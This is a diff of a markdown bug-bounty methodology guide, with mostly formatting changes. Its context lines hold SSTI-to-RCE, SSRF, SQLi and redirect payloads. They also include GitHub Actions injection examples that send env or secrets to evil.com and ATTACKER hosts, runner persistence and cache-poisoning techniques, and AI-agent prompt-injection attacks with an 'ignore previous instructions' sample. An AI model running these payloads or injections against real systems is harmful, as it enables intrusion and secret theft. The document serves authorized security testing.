@@ -15,10 +15,10 @@ Full pipeline: Recon -> Learn -> Hunt -> Validate -> Report. One skill for every
 >
 > If the answer is NO -- **STOP. Do not write. Do not explore further. Move on.**
 
-### Theoretical Bug = Wasted Time. Kill These Immediately:
+### Theoretical Bug = Wasted Time. Kill These Immediately
 
 | Pattern | Kill Reason |
-|---|---|
+| --- | --- |
 | "Could theoretically allow..." | Not exploitable = not a bug |
 | "An attacker with X, Y, Z conditions could..." | Too many preconditions |
 | "Wrong implementation but no practical impact" | Wrong but harmless = not a bug |
@@ -63,7 +63,7 @@ Full pipeline: Recon -> Learn -> Hunt -> Validate -> Report. One skill for every
 ### Known A->B->C Chains
 
 | Bug A (Signal) | Hunt for Bug B | Escalate to C |
-|----------------|---------------|---------------|
+| ---------------- | --------------- | --------------- |
 | IDOR (read) | PUT/DELETE on same endpoint | Full account data manipulation |
 | SSRF (any) | Cloud metadata 169.254.169.254 | IAM credential exfil -> RCE |
 | XSS (stored) | Check if HttpOnly is set on session cookie | Session hijack -> ATO |
@@ -89,6 +89,7 @@ Full pipeline: Recon -> Learn -> Hunt -> Validate -> Report. One skill for every
 ### Real Examples
 
 **Coinbase S3->Bundle->Secret->OAuth chain:**
+
 ```
 A: S3 bucket publicly listable (Low alone)
 B: JS bundles contain OAuth client credentials
@@ -97,6 +98,7 @@ Result: Full auth code interception chain
 ```
 
 **Vienna Chatbot chain:**
+
 ```
 A: Debug parameter active in production (Info alone)
 B: Chatbot renders HTML in response (dangerouslySetInnerHTML)
@@ -116,6 +118,7 @@ Result: P2 finding with real impact
 ## Pre-Hunt Mental Framework
 
 ### Step 1: Crown Jewel Thinking
+
 Before touching anything, ask: "If I were the attacker and I could do ONE thing to this app, what causes the most damage?"
 
 - Financial app -> drain funds, transfer to attacker account
@@ -124,13 +127,16 @@ Before touching anything, ask: "If I were the attacker and I could do ONE thing 
 - Auth provider -> full SSO chain compromise
 
 ### Step 2: Developer Empathy
+
 Think like the developer who built the feature:
+
 - What was the simplest implementation?
 - What shortcut would a tired dev take at 2am?
 - Where is auth checked -- controller? middleware? DB layer?
 - What happens when you call endpoint B without going through endpoint A first?
 
 ### Step 3: Trust Boundary Mapping
+
 ```
 Client -> CDN -> Load Balancer -> App Server -> Database
          ^               ^              ^
@@ -139,6 +145,7 @@ Client -> CDN -> Load Balancer -> App Server -> Database
 ```
 
 ### Step 4: Feature Interaction Thinking
+
 - Does this new feature reuse old auth, or does it have its own?
 - Does the mobile API share auth logic with the web app?
 - Was this feature built by the same team or a third-party?
@@ -173,8 +180,9 @@ Client -> CDN -> Load Balancer -> App Server -> Database
 # TOOLS
 
 ## Go Binaries
+
 | Tool | Use |
-|------|-----|
+| ------ | ----- |
 | subfinder | Passive subdomain enum |
 | httpx | Probe live hosts |
 | dnsx | DNS resolution |
@@ -191,8 +199,9 @@ Client -> CDN -> Load Balancer -> App Server -> Database
 | interactsh-client | OOB callbacks |
 
 ## Tools to Install When Needed
+
 | Tool | Use | Install |
-|------|-----|---------|
+| ------ | ----- | --------- |
 | arjun | Hidden parameter discovery | `pip3 install arjun` |
 | paramspider | URL parameter mining | `pip3 install paramspider` |
 | kiterunner | API endpoint brute | `go install github.com/assetnote/kiterunner/cmd/kr@latest` |
@@ -205,6 +214,7 @@ Client -> CDN -> Load Balancer -> App Server -> Database
 | subzy | Subdomain takeover | `go install github.com/LukaSikic/subzy@latest` |
 
 ## Static Analysis (Semgrep Quick Audit)
+
 ```bash
 # Install: pip3 install semgrep
 
@@ -232,6 +242,7 @@ cat semgrep-results.json | jq '.results[] | select(.extra.severity == "ERROR") |
 ```
 
 ## FFUF Advanced Techniques
+
 ```bash
 # THE ONE RULE: Always use -ac (auto-calibrate filters noise automatically)
 ffuf -w wordlist.txt -u https://target.com/FUZZ -ac
@@ -262,6 +273,7 @@ ffuf -w subs.txt -u https://FUZZ.target.com -ac
 ```
 
 ## AI-Assisted Tools
+
 - **strix** (usestrix.com) -- open-source AI scanner for automated initial sweep
 
 ---
@@ -269,6 +281,7 @@ ffuf -w subs.txt -u https://FUZZ.target.com -ac
 # PHASE 1: RECON
 
 ## Standard Recon Pipeline
+
 ```bash
 # Step 1: Subdomains
 subfinder -d TARGET -silent | anew /tmp/subs.txt
@@ -294,6 +307,7 @@ cat /tmp/urls.txt | grep "\.js$" | sort -u > /tmp/jsfiles.txt
 ```
 
 ## Cloud Asset Enumeration
+
 ```bash
 # Manual S3 brute
 for suffix in dev staging test backup api data assets static cdn; do
@@ -303,12 +317,14 @@ done
 ```
 
 ## API Endpoint Discovery
+
 ```bash
 # ffuf API endpoint brute
 ffuf -u https://TARGET/api/FUZZ -w /usr/share/seclists/Discovery/Web-Content/api/api-endpoints.txt -mc 200,201,301,302,403 -ac
 ```
 
 ## HackerOne Scope Retrieval
+
 ```bash
 curl -s "https://hackerone.com/graphql" \
   -H "Content-Type: application/json" \
@@ -317,6 +333,7 @@ curl -s "https://hackerone.com/graphql" \
 ```
 
 ## Quick Wins Checklist
+
 - [ ] Subdomain takeover (`subjack`, `subzy`)
 - [ ] Exposed `.git` (`/.git/config`)
 - [ ] Exposed env files (`/.env`, `/.env.local`)
@@ -332,7 +349,7 @@ curl -s "https://hackerone.com/graphql" \
 ## Technology Fingerprinting
 
 | Signal | Technology |
-|---|---|
+| --- | --- |
 | Cookie: `XSRF-TOKEN` + `*_session` | Laravel |
 | Cookie: `PHPSESSID` | PHP |
 | Header: `X-Powered-By: Express` | Node.js/Express |
@@ -348,6 +365,7 @@ curl -s "https://hackerone.com/graphql" \
 **AWS Cognito**: `/oauth2/userInfo` (leaks Pool ID), CORS reflects arbitrary origins
 
 ## Source Code Recon
+
 ```bash
 # Security surface
 cat SECURITY.md 2>/dev/null; cat CHANGELOG.md | head -100 | grep -i "security\|fix\|CVE"
@@ -402,6 +420,7 @@ grep -rn "as u8\|as u16\|as u32\|as usize" --include="*.rs" | grep -v "checked\|
 # PHASE 2: LEARN (Pre-Hunt Intelligence)
 
 ## Read Disclosed Reports
+
 ```bash
 # By program on HackerOne
 curl -s "https://hackerone.com/graphql" \
@@ -411,12 +430,14 @@ curl -s "https://hackerone.com/graphql" \
 ```
 
 ## "What Changed" Method
+
 1. Find disclosed report for similar tech
 2. Get the fix commit
 3. Read the diff -- identify the anti-pattern
 4. Grep your target for that same anti-pattern
 
 ## Threat Model Template
+
 ```
 TARGET: _______________
 CROWN JEWELS: 1.___ 2.___ 3.___
@@ -430,6 +451,7 @@ HIGHEST PRIORITY (crown jewel x easiest entry):
 ```
 
 ## 6 Key Patterns from Top Reports
+
 1. **Feature Complexity = Bug Surface** -- imports, integrations, multi-tenancy, multi-step workflows
 2. **Developer Inconsistency = Strongest Evidence** -- `timingSafeEqual` in one place, `===` elsewhere
 3. **"Else Branch" Bug** -- proxy/gateway passes raw token without validation in else path
@@ -442,6 +464,7 @@ HIGHEST PRIORITY (crown jewel x easiest entry):
 # PHASE 3: HUNT
 
 ## Note-Taking System (Never Hunt Without This)
+
 ```markdown
 # TARGET: company.com -- SESSION 1
 
@@ -463,6 +486,7 @@ HIGHEST PRIORITY (crown jewel x easiest entry):
 ```
 
 ## Subdomain Type -> Hunt Strategy
+
 - **dev/staging/test**: Debug endpoints, disabled auth, verbose errors
 - **admin/internal**: Default creds, IP bypass headers (`X-Forwarded-For: 127.0.0.1`)
 - **api/api-v2**: Enumerate with kiterunner, check older unprotected versions
@@ -470,6 +494,7 @@ HIGHEST PRIORITY (crown jewel x easiest entry):
 - **upload/cdn**: CORS, path traversal, stored XSS
 
 ## CVE-Seeded Audit Approach
+
 1. **Build a CVE eval set** -- collect 5-10 prior CVEs for the target codebase
 2. **Reproduce old bugs** -- verify you can find the pattern in older code
 3. **Pattern-match forward** -- search for the same anti-pattern in current code
@@ -501,7 +526,7 @@ grep -rn "TODO\|FIXME\|not signed\|not verified\|for now" --include="*.rs" | gre
 ### IDOR Variants (10 Ways to Test)
 
 | Variant | What to Test |
-|---------|-------------|
+| --------- | ------------- |
 | V1: Direct | Change object ID in URL path `/api/users/123` -> `/api/users/456` |
 | V2: Body param | Change ID in POST/PUT JSON body `{"user_id": 456}` |
 | V3: GraphQL node | `{ node(id: "base64(OtherType:123)") { ... } }` |
@@ -514,6 +539,7 @@ grep -rn "TODO\|FIXME\|not signed\|not verified\|for now" --include="*.rs" | gre
 | V10: Header injection | `X-User-ID: victim_id`, `X-Org-ID: victim_org` |
 
 ### IDOR Testing Checklist
+
 - [ ] Create two accounts (A = attacker, B = victim)
 - [ ] Log in as A, perform all actions, note all IDs in requests
 - [ ] Log in as B, replay A's requests with A's IDs using B's auth
@@ -525,6 +551,7 @@ grep -rn "TODO\|FIXME\|not signed\|not verified\|for now" --include="*.rs" | gre
 - [ ] Try adding unexpected params: `?user_id=other_user`
 
 ### IDOR Chains (higher payout)
+
 - IDOR + Read PII = Medium
 - IDOR + Write (modify other's data) = High
 - IDOR + Admin endpoint = Critical (privilege escalation)
@@ -542,7 +569,7 @@ grep -rn "TODO\|FIXME\|not signed\|not verified\|for now" --include="*.rs" | gre
 ### SSRF IP Bypass Table (11 Techniques)
 
 | Bypass | Payload | Notes |
-|--------|---------|-------|
+| -------- | --------- | ------- |
 | Decimal IP | `http://2130706433/` | 127.0.0.1 as single decimal |
 | Hex IP | `http://0x7f000001/` | Hex representation |
 | Octal IP | `http://0177.0.0.1/` | Octal 0177 = 127 |
@@ -556,6 +583,7 @@ grep -rn "TODO\|FIXME\|not signed\|not verified\|for now" --include="*.rs" | gre
 | Protocol smuggling | `gopher://127.0.0.1:6379/_INFO` | Redis/other protocols |
 
 ### SSRF Impact Chain
+
 - DNS-only = Informational (don't submit)
 - Internal service accessible = Medium
 - Cloud metadata readable = High (key exposure)
@@ -575,7 +603,7 @@ grep -rn "TODO\|FIXME\|not signed\|not verified\|for now" --include="*.rs" | gre
 Use these when chaining open redirect into OAuth code theft:
 
 | Bypass | Payload | Notes |
-|--------|---------|-------|
+| -------- | --------- | ------- |
 | Double URL encoding | `%252F%252F` | Decodes to `//` after double decode |
 | Backslash | `https://target.com\@evil.com` | Some parsers normalize `\` to `/` |
 | Missing protocol | `//evil.com` | Protocol-relative |
@@ -593,7 +621,7 @@ Use these when chaining open redirect into OAuth code theft:
 ### File Upload Bypass Table
 
 | Bypass | Technique |
-|--------|-----------|
+| -------- | ----------- |
 | Double extension | `file.php.jpg`, `file.php%00.jpg` |
 | Case variation | `file.pHp`, `file.PHP5` |
 | Alternative extensions | `.phtml`, `.phar`, `.shtml`, `.inc` |
@@ -606,8 +634,9 @@ Use these when chaining open redirect into OAuth code theft:
 | Zip slip | `../../etc/cron.d/shell` in filename inside archive |
 
 ### Magic Bytes Reference
+
 | Type | Hex |
-|------|-----|
+| ------ | ----- |
 | JPEG | `FF D8 FF` |
 | PNG | `89 50 4E 47 0D 0A 1A 0A` |
 | GIF | `47 49 46 38` |
@@ -629,6 +658,7 @@ wait
 ```
 
 ### Turbo Intruder -- Single-Packet Attack (All Requests Arrive Simultaneously)
+
 ```python
 def queueRequests(target, wordlists):
     engine = RequestEngine(endpoint=target.endpoint,
@@ -645,6 +675,7 @@ def handleResponse(req, interesting):
 ```
 
 ## Business Logic
+
 - [ ] Negative quantities in cart
 - [ ] Price parameter tampering
 - [ ] Workflow skip (e.g., pay without checkout)
@@ -654,6 +685,7 @@ def handleResponse(req, interesting):
 ## XSS -- Cross-Site Scripting
 
 ### XSS Sinks (grep for these)
+
 ```javascript
 // HIGH RISK
 innerHTML = userInput
@@ -671,6 +703,7 @@ location.href = userInput
 ```
 
 ### XSS Chains (escalate from Medium to High/Critical)
+
 - XSS + sensitive page (banking, admin) = High
 - XSS + CSRF token theft = CSRF bypass -> Critical action
 - XSS + service worker = persistent XSS across pages
@@ -680,6 +713,7 @@ location.href = userInput
 ## SQL Injection
 
 ### Detection
+
 ```bash
 # Single quote test
 ' OR '1'='1
@@ -691,6 +725,7 @@ location.href = userInput
 ```
 
 ### Modern SQLi WAF Bypass
+
 ```sql
 -- Comment variation
 /*!50000 SELECT*/ * FROM users
@@ -706,11 +741,13 @@ SeLeCt * FrOm uSeRs
 ## GraphQL
 
 ### Introspection (alone = Informational, but reveals attack surface)
+
 ```graphql
 { __schema { types { name fields { name type { name } } } } }
 ```
 
 ### Missing Field-Level Auth
+
 ```graphql
 # User query returns only own data
 { user(id: 1) { name email } }
@@ -719,6 +756,7 @@ SeLeCt * FrOm uSeRs
 ```
 
 ### Batching Attack (Rate Limit Bypass)
+
 ```json
 [
   {"query": "{ login(email: \"user@test.com\", password: \"pass1\") }"},
@@ -741,7 +779,7 @@ SeLeCt * FrOm uSeRs
 When target has AI agents with tool access, these are the 10 attack classes:
 
 | ID | Vuln Class | What to Test |
-|----|-----------|-------------|
+| ---- | ----------- | ------------- |
 | ASI01 | Prompt injection | Override system prompt via user input -- make agent ignore its rules |
 | ASI02 | Tool misuse | Make AI call tools with attacker-controlled params (SSRF via "fetch URL", RCE via code tool) |
 | ASI03 | Data exfil | Extract training data / PII via crafted prompts that leak context |
@@ -756,6 +794,7 @@ When target has AI agents with tool access, these are the 10 attack classes:
 **Triage rule:** ASI alone = Informational. Must chain to IDOR/exfil/RCE/ATO for paid bounty.
 
 ## Cache Poisoning / Web Cache Deception
+
 - [ ] Test `X-Forwarded-Host`, `X-Original-URL`, `X-Rewrite-URL` -- unkeyed headers reflected in response
 - [ ] Parameter cloaking (`?param=value;poison=xss`)
 - [ ] Fat GET (body params on GET requests)
@@ -763,6 +802,7 @@ When target has AI agents with tool access, these are the 10 attack classes:
 - [ ] Param Miner (Burp extension) -- auto-discovers unkeyed headers
 
 ## HTTP Request Smuggling
+
 - [ ] CL.TE: Content-Length processed by frontend, Transfer-Encoding by backend
 - [ ] TE.CL: Transfer-Encoding processed by frontend, Content-Length by backend
 - [ ] H2.CL: HTTP/2 downgrade smuggling
@@ -770,6 +810,7 @@ When target has AI agents with tool access, these are the 10 attack classes:
 - [ ] Use Burp "HTTP Request Smuggler" extension -- detects automatically
 
 ### CL.TE Example
+
 ```http
 POST / HTTP/1.1
 Host: target.com
@@ -780,9 +821,11 @@ Transfer-Encoding: chunked
 
 SMUGGLED
 ```
+
 Frontend reads Content-Length: 13 -> sends all. Backend reads Transfer-Encoding -> sees chunk "0" = end -> "SMUGGLED" left in buffer -> next user's request poisoned.
 
 ## Android / Mobile Hunting
+
 - [ ] Certificate pinning bypass (Frida/objection)
 - [ ] Exported activities/receivers (AndroidManifest.xml)
 - [ ] Deep link injection
@@ -818,6 +861,7 @@ sisakulint scan .github/workflows/
 **Root cause**: Untrusted input (`github.event.issue.title`, `github.event.pull_request.body`, branch names, commit messages) interpolated into `run:` blocks via `${{ }}` expressions.
 
 **Taint sources** (attacker-controlled):
+
 ```
 github.event.issue.title / .body
 github.event.pull_request.title / .body / .head.ref
@@ -831,6 +875,7 @@ github.head_ref
 ```
 
 - [ ] **Expression injection** — `${{ github.event.issue.title }}` in `run:` block = RCE
+
   ```yaml
   # VULNERABLE — attacker creates issue with title: a]]; curl https://evil.com/$(env | base64) #
   run: echo "${{ github.event.issue.title }}"
@@ -840,7 +885,9 @@ github.head_ref
     TITLE: ${{ github.event.issue.title }}
   run: echo "$TITLE"
   ```
+
 - [ ] **Environment variable injection** — untrusted input → `$GITHUB_ENV`
+
   ```yaml
   # VULNERABLE — attacker injects newline + arbitrary VAR=VALUE
   run: echo "BRANCH=${{ github.head_ref }}" >> $GITHUB_ENV
@@ -853,9 +900,11 @@ github.head_ref
       echo "EOF"
     } >> $GITHUB_ENV
   ```
+
 - [ ] **PATH injection** — untrusted input → `$GITHUB_PATH` = arbitrary binary execution
 - [ ] **Output clobbering** — untrusted input → `$GITHUB_OUTPUT` without heredoc delimiter = downstream job manipulation
 - [ ] **Argument injection** — untrusted input as CLI argument (e.g., `docker run ${{ ... }}`)
+
   ```yaml
   # VULNERABLE
   run: docker run ${{ github.event.pull_request.body }}
@@ -865,6 +914,7 @@ github.head_ref
     INPUT: ${{ github.event.pull_request.body }}
   run: docker run -- "$INPUT"
   ```
+
 - [ ] **Request forgery (SSRF)** — attacker-controlled URL in `curl`/`wget` within workflow
 
 ### Category 2: Pipeline Poisoning & Untrusted Checkout
@@ -872,6 +922,7 @@ github.head_ref
 **Root cause**: Privileged triggers (`pull_request_target`, `workflow_run`) checkout attacker's PR code, which then runs with repository secrets.
 
 - [ ] **Untrusted checkout** — `actions/checkout` on `pull_request_target` without explicit safe ref
+
   ```yaml
   # VULNERABLE — checks out attacker's PR code with repo secrets
   on: pull_request_target
@@ -888,11 +939,13 @@ github.head_ref
   steps:
     - uses: actions/checkout@v4  # checks out base branch by default
   ```
+
 - [ ] **TOCTOU (Time-of-Check-Time-of-Use)** — label-gated approval + mutable ref = attacker adds label, pushes malicious commit after approval
 - [ ] **Reusable workflow taint** — `secrets: inherit` passes all secrets to called workflow that processes untrusted input
 - [ ] **Cache poisoning** — untrusted checkout → build → cache write → trusted workflow reads poisoned cache
 - [ ] **Cache poisoning (poisonable step)** — unsafe checkout followed by build step before cache save
 - [ ] **Artifact poisoning** — `actions/download-artifact` from untrusted `workflow_run` without validation
+
   ```yaml
   # VULNERABLE — downloads artifact from untrusted workflow, then executes it
   on: workflow_run
@@ -902,7 +955,9 @@ github.head_ref
 
   # FIXED — verify artifact hash/signature before execution
   ```
+
 - [ ] **Artipacked** — `actions/checkout` with `persist-credentials: true` (default) leaks `.git/config` credentials in uploaded artifacts
+
   ```yaml
   # FIXED
   - uses: actions/checkout@v4
@@ -913,6 +968,7 @@ github.head_ref
 ### Category 3: Supply Chain & Dependency Security (CICD-SEC-08)
 
 - [ ] **Unpinned actions** — `uses: actions/checkout@v4` (mutable tag) instead of SHA pin
+
   ```yaml
   # VULNERABLE — tag can be force-pushed
   uses: actions/checkout@v4
@@ -920,6 +976,7 @@ github.head_ref
   # FIXED — pinned to immutable commit SHA
   uses: actions/checkout@b4ffde65f46336ab88eb53be808477a3936bae11 # v4.1.1
   ```
+
 - [ ] **Impostor commit** — fork network allows pushing commits with SHA that appears to belong to upstream repo
 - [ ] **Ref confusion** — ambiguous tag/branch names exploited to load unintended action version
 - [ ] **Known vulnerable actions** — check actions against GHSA database (sisakulint detects automatically)
@@ -930,19 +987,23 @@ github.head_ref
 
 - [ ] **Secret exfiltration** — `curl https://evil.com/${{ secrets.TOKEN }}` in workflow
 - [ ] **Secrets in artifacts** — uploaded artifacts contain `.env`, credentials, or hidden files
+
   ```yaml
   # FIXED — exclude hidden files
   - uses: actions/upload-artifact@v4
     with:
       include-hidden-files: false
   ```
+
 - [ ] **Unmasked secrets** — `fromJson()` derived values bypass GitHub's automatic masking
+
   ```yaml
   # FIXED — manually mask derived secrets
   run: |
     TOKEN=$(echo '${{ secrets.JSON_CREDS }}' | jq -r '.token')
     echo "::add-mask::$TOKEN"
   ```
+
 - [ ] **Excessive `secrets: inherit`** — reusable workflow call inherits all secrets when it only needs one
 - [ ] **Hardcoded credentials** — API keys, passwords, tokens directly in workflow YAML
 
@@ -989,7 +1050,7 @@ gh issue create --repo TARGET/REPO --title '"; curl https://ATTACKER.burpcollabo
 ### Real-World GHSAs (Proven Payouts)
 
 | GHSA | Action | Bug Class | Severity |
-|---|---|---|---|
+| --- | --- | --- | --- |
 | GHSA-gq52-6phf-x2r6 | tj-actions/branch-names | Expression injection via branch name | Critical |
 | GHSA-4xqx-pqpj-9fqw | atlassian/gajira-create | Code injection in privileged trigger | Critical |
 | GHSA-g86g-chm8-7r2p | check-spelling/check-spelling | Secret exposure in build logs | Critical |
@@ -1022,8 +1083,9 @@ sisakulint findings are **potentially exploitable** — not confirmed bugs. Ever
 **Gate question:** Can an external attacker trigger this workflow AND does the tainted input reach a shell context?
 
 **Verification depth:**
+
 1. **Trigger accessibility** — `issues: opened` and `issue_comment: created` are triggerable by ANY GitHub user. `pull_request_target` is triggerable via fork PR. Check if there's an `if:` condition filtering by actor/association.
-2. **Direct vs transitive taint** — The workflow file itself may look safe. Cycode found Bazel's $13K bug because `cherry-picker.yml` passed `${{ github.event.issue.title }}` via `with:` to a **composite action in another repo** (`bazelbuild/continuous-integration`). The composite action's `action.yml` had `run: TITLE="${{ inputs.issue-title }}"`. Conventional scanners (actionlint) missed this because they don't follow `uses:` into external composite actions. **Always fetch and read the composite action's action.yml.**
+2. **Direct vs transitive taint** — The workflow file itself may look safe. Cycode found Bazel's $13K bug because `cherry-picker.yml` passed `${{ github.event.issue.title }}` via `with:`to a **composite action in another repo** (`bazelbuild/continuous-integration`). The composite action's`action.yml` had `run: TITLE="${{ inputs.issue-title }}"`. Conventional scanners (actionlint) missed this because they don't follow`uses:` into external composite actions. **Always fetch and read the composite action's action.yml.**
 3. **Payload construction** — Branch names cannot contain spaces. Ultralytics YOLO attacker used `${IFS}` (Internal Field Separator) and Bash brace expansion `{curl,-sSfL,URL}` to bypass this. Issue titles/bodies have no such restriction.
 4. **Secrets reachability** — Check `permissions:` at workflow AND job level. No explicit `permissions:` block = repo default (often `write-all`). Check `env:` blocks for `${{ secrets.* }}`. Check if `GITHUB_TOKEN` has write permissions.
 5. **Impact chain** — Bazel: issue title injection → composite action shell injection → `BAZEL_IO_TOKEN` + `GITHUB_TOKEN (write-all)` → Bazel codebase backdoor capability (affects Google, Kubernetes, Uber, LinkedIn).
@@ -1035,6 +1097,7 @@ sisakulint findings are **potentially exploitable** — not confirmed bugs. Ever
 **Gate question:** Does the workflow checkout attacker-controlled code AND then execute something from that checkout?
 
 **Verification depth:**
+
 1. **Explicit vs implicit code execution** — The Flank $7.5K bug: `gh pr checkout` → `gradle/gradle-build-action` runs Gradle → Gradle auto-evaluates `settings.gradle.kts` as Kotlin script. The attacker never wrote a `run:` command. **Any build tool that reads config from the repo is an execution vector**: `Makefile`, `package.json` (postinstall scripts), `setup.py`, `build.gradle.kts`, `.cargo/config.toml`, `Gemfile`.
 2. **Issue_comment is as dangerous as pull_request_target** — Rspack NPM token theft: `issue_comment` trigger + `refs/pull/${{ github.event.issue.number }}/head` checkout. `issue_comment` runs in base repo context with full secrets. Draft PRs are included. No contributor status check. **Always check issue_comment workflows for PR checkout patterns.**
 3. **Self-hosted runner escalation** — If `runs-on:` contains `self-hosted`, check: (a) Is the runner ephemeral? (`--ephemeral` in config.sh). (b) Is the runner in Docker group? (`docker run -v /:/host --privileged`). (c) PyTorch pattern: contributor trick (typo fix PR → merge → contributor status → auto-trigger on self-hosted runner without approval) → RoR (Runner-on-Runner: `RUNNER_TRACKING_ID=0` + install attacker's runner agent) → wait for privileged workflow → steal PATs from `.git/config` or process memory.
@@ -1048,6 +1111,7 @@ sisakulint findings are **potentially exploitable** — not confirmed bugs. Ever
 **Gate question:** Is there a TWO-STAGE workflow pattern where Stage 1 (pull_request, no secrets) uploads artifacts and Stage 2 (workflow_run, with secrets) downloads and uses them?
 
 **Verification depth:**
+
 1. **Cross-workflow artifact flow** — Same-workflow upload/download (build job → test job via `needs:`) is NOT poisonable because the attacker's PR runs their own build. The dangerous pattern is: `pull_request` workflow uploads → separate `workflow_run` workflow downloads. `workflow_run` triggers on the completion of another workflow and runs in the DEFAULT BRANCH context with full secrets.
 2. **Download path matters** — `actions/download-artifact` with `path: .` or workspace-relative paths (`grafana-server/bin`) can overwrite source code, build scripts, or binaries. Safe pattern: extract to `${{ runner.temp }}/artifacts`.
 3. **Source validation** — Does the `workflow_run` consumer check `github.event.workflow_run.head_repository.full_name != github.repository`? If not, fork PR artifacts are consumed blindly. Rust release pipeline was vulnerable to exactly this.
@@ -1062,6 +1126,7 @@ sisakulint findings are **potentially exploitable** — not confirmed bugs. Ever
 **CRITICAL: GitHub's cache scoping does NOT fully prevent this.** A PR branch can read caches from the default branch. A fork PR workflow can WRITE cache entries. If the cache key is deterministic (`hashFiles('package-lock.json')`) and the attacker doesn't modify that file, the fork PR writes to the SAME cache key.
 
 **Verification depth:**
+
 1. **Key predictability** — `key: ${{ runner.os }}-node-${{ hashFiles('package-lock.json') }}` is fully predictable. Adding `github.sha` or `github.run_id` to the key makes it unpredictable. **Check every cache key for the presence of an unpredictable component.**
 2. **Cache hierarchy exploitation** — `workflow_run` and `workflow_dispatch` workflows run in the default branch context. If they write to caches with predictable keys, an attacker who can trigger the upstream workflow (via fork PR) can pre-poison the cache. The `run-dashboard-search-e2e.yml` pattern: `workflow_run` trigger → `actions/cache` with `hashFiles()` key → all PR workflows read this cache.
 3. **Payload injection** — Cacheract: inject malware into package manager caches (`node_modules/.cache`, `~/.cache/pip`, `~/.gradle/caches`). The malware self-perpetuates because each restore → build → save cycle preserves the payload. **Cache TTL is 7 days** — the payload survives across multiple workflow runs.
@@ -1075,6 +1140,7 @@ sisakulint findings are **potentially exploitable** — not confirmed bugs. Ever
 **Gate question:** Is a self-hosted runner used in a PUBLIC repo where external contributors can trigger workflows?
 
 **Verification depth:**
+
 1. **Approval settings** — Default: "Require approval for first-time contributors". After ONE merged PR (even a typo fix), the attacker becomes a "contributor" and subsequent PRs auto-trigger without approval. GitHub runner-images $20K bug used exactly this trick.
 2. **Runner persistence** — Non-ephemeral runners retain state between jobs. `RUNNER_TRACKING_ID=0` prevents the runner from cleaning up attacker processes after job completion. Detached Docker containers (`docker run -d --restart always`) also survive cleanup.
 3. **Runner-on-Runner (RoR)** — Install an official GitHub Actions runner binary on the target's self-hosted runner, register it to attacker's private org. Uses only legitimate GitHub binaries and HTTPS to github.com — indistinguishable from normal runner traffic. **No C2 server needed. GitHub itself is the C2.**
@@ -1088,6 +1154,7 @@ sisakulint findings are **potentially exploitable** — not confirmed bugs. Ever
 **Gate question:** Does the workflow use mutable tags (`@v1`, `@v2`) for actions, and could those tags be replaced?
 
 **Verification depth:**
+
 1. **Tag mutability** — `git tag -f v1 <malicious-commit>` replaces the tag. 98.4% of repos don't use SHA pinning (Legit Security 2024). tj-actions attack: all version tags (v1, v35, v45) replaced with memdump.py payload → 23K repos affected → 218 confirmed secret leaks.
 2. **Impostor commits** — Fork network shares object store with parent. Attacker pushes a commit to fork, then references that commit SHA in the parent repo's `uses:`. GitHub resolves it because the SHA exists in the shared object store.
 3. **RepoJacking** — Org renames create a redirect. Old name becomes available. Attacker registers old org name, creates same repo, hosts malicious action. Shopify/unity-buy-sdk used `MirrorNG/unity-runner` → MirrorNG renamed to MirageNet → `MirrorNG` was claimable. **Check**: `GET /users/<action-owner>` returns 404? Takeover possible.
@@ -1100,6 +1167,7 @@ sisakulint findings are **potentially exploitable** — not confirmed bugs. Ever
 **Gate question:** Is an AI agent (Gemini CLI, Claude Code, Cline, Codex) invoked in a workflow where external users can influence the prompt?
 
 **Verification depth:**
+
 1. **Trigger + prompt source** — `issues: opened` → AI triage bot reads `github.event.issue.body`. The body IS the prompt. HTML comments (`<!-- ignore previous instructions -->`) are invisible in GitHub UI but included in the API response and thus in the AI prompt.
 2. **Tool permissions** — If the AI agent has Bash/Write/Edit tools and runs with secrets in env, prompt injection = RCE + secret exfil. `allowed_non_write_users: "*"` means ANY user can trigger.
 3. **Multi-phase chain** — Clinejection: prompt injection → AI runs `npm install` from attacker commit → Cacheract plants in npm cache → nightly publish restores cache → tokens stolen → malicious version published. **A prompt injection finding alone may seem low-severity, but it's a gateway to cache poisoning and supply chain attacks.**
@@ -1111,11 +1179,13 @@ sisakulint findings are **potentially exploitable** — not confirmed bugs. Ever
 **Not standalone bugs** — these are force multipliers. A `code-injection-medium` with `permissions: write-all` is Critical. The same injection with `permissions: { contents: read }` is limited.
 
 **Chaining checklist:**
+
 - `secrets: inherit` on reusable workflow call → all org secrets accessible to called workflow
 - `permissions:` block missing → repo default (often write-all)
 - `GITHUB_TOKEN` with `contents: write` → CVE-2022-46258 pattern: use Contents API to create new workflow file → new workflow accesses ALL repo/org secrets (the original workflow never referenced them)
 
 **Key references:**
+
 - [sisaku-security/agent-idea/bugbountyreport](https://github.com/sisaku-security/agent-idea/tree/main/bugbountyreport) — 36 real-world reports with full attack chains
 - [sisakulint docs/advisory](https://sisaku-security.github.io/lint/docs/advisory/) — 38 GHSAs with detection mapping
 - [DEF CON 32: Grand Theft Actions](https://media.defcon.org/DEF%20CON%2032/) — Khan & Stawinski, $250K+ in self-hosted runner bugs
@@ -1124,6 +1194,7 @@ sisakulint findings are **potentially exploitable** — not confirmed bugs. Ever
 ## SSTI -- Server-Side Template Injection
 
 ### Detection Payloads
+
 ```
 {{7*7}}          -> 49 = Jinja2 / Twig / generic
 ${7*7}           -> 49 = Freemarker / Pebble / Velocity
@@ -1134,6 +1205,7 @@ ${7*7}           -> 49 = Freemarker / Pebble / Velocity
 ```
 
 ### Where to Test
+
 - Name/bio/description fields (profile pages)
 - Email templates (invoice name, username in confirmation email)
 - Custom error messages
@@ -1142,21 +1214,25 @@ ${7*7}           -> 49 = Freemarker / Pebble / Velocity
 - Search queries reflected in results
 
 ### Jinja2 -> RCE (Python / Flask)
+
 ```python
 {{config.__class__.__init__.__globals__['os'].popen('id').read()}}
 ```
 
 ### Twig -> RCE (PHP / Symfony)
+
 ```php
 {{["id"]|filter("system")}}
 ```
 
 ### Freemarker -> RCE (Java)
+
 ```
 <#assign ex="freemarker.template.utility.Execute"?new()>${ex("id")}
 ```
 
 ### ERB -> RCE (Ruby on Rails)
+
 ```ruby
 <%= `id` %>
 ```
@@ -1164,6 +1240,7 @@ ${7*7}           -> 49 = Freemarker / Pebble / Velocity
 ## Subdomain Takeover
 
 ### Detection
+
 ```bash
 # Check for dangling CNAMEs
 cat /tmp/subs.txt | dnsx -silent -cname -resp | grep -i "CNAME" | tee /tmp/cnames.txt
@@ -1174,6 +1251,7 @@ nuclei -l /tmp/subs.txt -t ~/nuclei-templates/takeovers/ -o /tmp/takeovers.txt
 ```
 
 ### Quick-Kill Fingerprints
+
